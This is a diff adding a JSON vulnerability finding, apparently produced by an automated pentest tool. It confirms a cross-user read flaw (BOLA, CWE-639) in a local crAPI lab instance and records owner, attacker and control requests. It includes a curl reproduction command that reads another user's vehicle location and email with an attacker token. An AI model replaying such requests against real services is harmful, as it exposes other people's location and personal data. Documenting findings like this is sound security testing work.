@@ -1,0 +1,106 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "ui-faf4e351",
+  "title": "BOLA: cross-user read by uuid",
+  "created_at": "2026-11-25T14:13:26+00:00",
+  "verdict": "CONFIRMED",
+  "asset": {
+    "target": "http://127.0.0.1:8888",
+    "component": "/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location"
+  },
+  "scope": {
+    "program": "crapi-local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "reconflow ui",
+    "asserted_at": "2026-11-25T14:13:26+00:00"
+  },
+  "claims": [
+    {
+      "claim": "attacker reads another user's object",
+      "observed": "{\"carId\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"vehicleLocation\":{\"id\":2,\"latitude\":\"31.2"
+    },
+    {
+      "claim": "body is identical to the owner's",
+      "observed": "replay comparison"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+        "status": 200,
+        "http_exchange_id": "ex-f8b36caad0df",
+        "response_excerpt": "{\"carId\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"vehicleLocation\":{\"id\":2,\"latitude\":\"31.284788\",\"longitude\":\"-92.471176\"},\"fullName\":\"testB\",\"email\":\"testB@gmail.com\"}",
+        "response_sha256": "a27878b62d05d8b6b526ba41c1e8a5ce43fe0213c23c1cbc2586e72e2502417a"
+      },
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+        "status": 200,
+        "http_exchange_id": "ex-1f436e31737a",
+        "response_excerpt": "{\"carId\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"vehicleLocation\":{\"id\":2,\"latitude\":\"31.284788\",\"longitude\":\"-92.471176\"},\"fullName\":\"testB\",\"email\":\"testB@gmail.com\"}",
+        "response_sha256": "a27878b62d05d8b6b526ba41c1e8a5ce43fe0213c23c1cbc2586e72e2502417a"
+      },
+      {
+        "role": "attacker-replay",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+        "status": 200,
+        "http_exchange_id": "ex-ac2f82d027be",
+        "response_excerpt": "{\"carId\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"vehicleLocation\":{\"id\":2,\"latitude\":\"31.284788\",\"longitude\":\"-92.471176\"},\"fullName\":\"testB\",\"email\":\"testB@gmail.com\"}",
+        "response_sha256": "a27878b62d05d8b6b526ba41c1e8a5ce43fe0213c23c1cbc2586e72e2502417a"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/00000000-0000-0000-0000-000000000000/location",
+        "status": 404,
+        "http_exchange_id": "ex-cade9af72f08",
+        "response_excerpt": "{\"message\":\"Sorry we didn't get vehicle for user: \",\"status\":0}",
+        "response_sha256": "daadc98db80337c8c41b848fdffd37aef766eb219f7278977fc379116b6ac1e2"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+        "observed": "HTTP 200 (run 1)"
+      },
+      {
+        "command": "http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+        "observed": "HTTP 200 (run 2)"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "random uuid",
+      "expected": "not 200",
+      "observed": "HTTP 404"
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -x http://127.0.0.1:8081 -H 'Authorization: Bearer $ATTACKER' http://127.0.0.1:8888/identity/api/v2/vehicle/76f4032d-dfe4-4366-a1cd-f98cc5191112/location",
+    "steps": [
+      "login as attacker",
+      "GET the victim uuid"
+    ]
+  },
+  "impact": {
+    "data": "object readable across accounts",
+    "who": "any authenticated user",
+    "cwe": "CWE-639",
+    "cvss": "5.3"
+  },
+  "kill_criteria": [
+    "attacker arm not 200",
+    "control arm returns 200"
+  ],
+  "packet_sha256": "042b2ef6e788d38ad5519de49962fd8636e6b083697ab0036d372faee7504fbf"
+}
